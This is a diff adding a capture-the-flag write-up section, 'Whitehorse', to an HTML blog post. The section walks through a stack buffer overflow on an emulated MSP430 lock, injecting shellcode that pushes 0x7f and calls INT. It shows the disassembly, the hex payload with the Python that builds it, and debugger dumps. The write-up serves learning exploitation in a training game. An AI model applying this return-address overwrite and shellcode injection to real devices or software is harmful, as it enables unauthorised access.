@@ -68,6 +68,7 @@
 <ul>
 <li><a href="#johannesburg" id="id1">Johannesburg</a></li>
 <li><a href="#reykjavik" id="id2">Reykjavik</a></li>
+<li><a href="#whitehorse" id="id3">Whitehorse</a></li>
 </ul>
 </aside>
 <p></p>
@@ -237,6 +238,86 @@ Go back to the world map to see what new warehouses they find.
 The CPU completed in 22714 cycles.</pre>
 <p>Again, it seems like not being bogged down in the details (e.g. the <cite>enc</cite> function)
 pays off.</p>
+</section>
+<section id="whitehorse">
+<h2><a href="#whitehorse">Whitehorse</a></h2>
+<p>This level closely resembles Johannesburg, but with the notable difference of
+containing no <cite>unlock_door</cite> function. Again, <cite>main</cite> calls a single <cite>login</cite> function
+where we see a new <cite>conditional_unlock_door</cite> function</p>
+<pre class="m-code">44f4 &lt;login&gt;
+44f4:  3150 f0ff      add     #0xfff0, sp
+44f8:  3f40 7044      mov     #0x4470 &quot;Enter the password to continue.&quot;, r15
+44fc:  b012 9645      call    #0x4596 &lt;puts&gt;
+4500:  3f40 9044      mov     #0x4490 &quot;Remember: passwords are between 8 and 16 characters.&quot;, r15
+4504:  b012 9645      call    #0x4596 &lt;puts&gt;
+4508:  3e40 3000      mov     #0x30, r14
+450c:  0f41           mov     sp, r15
+450e:  b012 8645      call    #0x4586 &lt;getsn&gt;
+4512:  0f41           mov     sp, r15
+4514:  b012 4644      call    #0x4446 &lt;conditional_unlock_door&gt;
+4518:  0f93           tst     r15
+451a:  0324           jz      #0x4522 &lt;login+0x2e&gt;
+451c:  3f40 c544      mov     #0x44c5 &quot;Access granted.&quot;, r15
+4520:  023c           jmp     #0x4526 &lt;login+0x32&gt;
+4522:  3f40 d544      mov     #0x44d5 &quot;That password is not correct.&quot;, r15
+4526:  b012 9645      call    #0x4596 &lt;puts&gt;
+452a:  3150 1000      add     #0x10, sp
+452e:  3041           ret</pre>
+<p>Right away we notice that we have a 30 bytes input buffer from <cite>0x4508</cite> and that
+the same exploit from the jump in the stack pointer right before the end of
+<cite>login</cite> might be usable. Sending a <cite>pattern</cite> payload confirms it (from <cite>0x452a</cite>):</p>
+<pre class="m-code">&gt; r sp+10
+   40b2:   655a 5a5a 665a 5a5a  eZZZfZZZ
+   40ba:   675a 5a5a 685a 5a5a  gZZZhZZZ
+   40c2:   695a 5a5a 6a5a 5a5a  iZZZjZZZ
+   40ca:   6b5a 5a5a 6c5a 5a5a  kZZZlZZZ</pre>
+<p>So it's clear we can manipulate the instruction pointer when <cite>login</cite> returns,
+but now the question becomes to where? Previously we could jump to an existing
+memory location which would unlock the door, but now this is unavailable.</p>
+<p>However, we still have access to the <cite>INT</cite> function, which unlocks the door if
+provided the argument <cite>0x7f</cite> as we could see in previous challenges.</p>
+<p>It seems like we now have to make the instruction pointer point to some CPU
+instructions we crafted ourselves rather than a simple memory location!</p>
+<p>Looking at instructions from <cite>conditional_unlock_door</cite>, we can gather the pieces
+we need:</p>
+<pre class="m-code">445c:  3012 7e00      push    #0x7e
+4460:  b012 3245      call    #0x4532 &lt;INT&gt;</pre>
+<p>we can see that the <cite>opcode</cite> for <cite>call</cite> is <cite>b012</cite> and that the opcode for <cite>push</cite>.
+is <cite>3012</cite>.</p>
+<p>To summarize, the plan is to</p>
+<ol>
+<li>Store a memory location at index 16 of the input buffer (<cite>eZZZ</cite>)</li>
+<li>That memory location should point to somewhere in the input buffer itself where
+we stored CPU instructions to load <cite>0x7f</cite> on the stack and then call <cite>INT</cite></li>
+</ol>
+<p>So given the memory location must be at <cite>0x40b2</cite>, we can point right after those
+2 bytes to <cite>0x40b4</cite> (minding the endianness) and insert <cite>3012 7f00 b012 3245</cite>,
+which would be &quot;call <cite>INT</cite> with <cite>0x7f</cite>.</p>
+<pre class="m-code"><span class="o">&gt;&gt;&gt;</span> <span class="nb">print</span><span class="p">((</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span><span class="o">*</span><span class="mi">16</span> <span class="o">+</span> <span class="nb">bytearray</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="s2">&quot;b440 3012 7f00 b012 3245&quot;</span><span class="p">))</span><span class="o">.</span><span class="n">hex</span><span class="p">())</span>
+<span class="o">&gt;&gt;&gt;</span> <span class="s1">&#39;41414141414141414141414141414141b44030127f00b0123245&#39;</span>
+
+<span class="n">Re</span><span class="o">-</span><span class="n">running</span> <span class="k">with</span> <span class="n">this</span> <span class="n">payload</span> <span class="ow">and</span> <span class="n">stepping</span> <span class="n">when</span> <span class="n">the</span> <span class="n">function</span> <span class="n">returns</span><span class="p">,</span> <span class="n">we</span> <span class="n">can</span>
+<span class="n">see</span> <span class="n">that</span> <span class="n">it</span> <span class="n">seems</span> <span class="n">to</span> <span class="n">work</span><span class="err">!</span></pre>
+<pre class="m-code">&gt; r pc
+   40b4:   3012 7f00 b012 3245  0....2E
+   40bc:   0000 0000 0000 0000  ........
+   40c4:   0000 0000 0000 0000  ........
+   40cc:   0000 0000 0000 0000  ........</pre>
+<p>and we can see the CPU processing the instruction we injected</p>
+<pre class="m-code">3012 7f00
+push #0x7f</pre>
+<p>Stepping once more, we can see the instruction worked</p>
+<pre class="m-code">&gt; r sp
+   40b2:   7f00 3012 7f00 b012  .0....
+   40ba:   3245 0000 0000 0000  2E......
+   40c2:   0000 0000 0000 0000  ........
+   40ca:   0000 0000 0000 0000  ........</pre>
+<p>and we can see the stack grew over the <cite>0x40b4</cite> location we injected in our buffer.</p>
+<p>Now, moment of truth:</p>
+<pre>Our operatives are entering the building.
+Go back to the world map to see what new warehouses they find.
+The CPU completed in 5178 cycles.</pre>
+<p>Let's GO!</p>
 </section>
 <!-- /content -->
         </div>
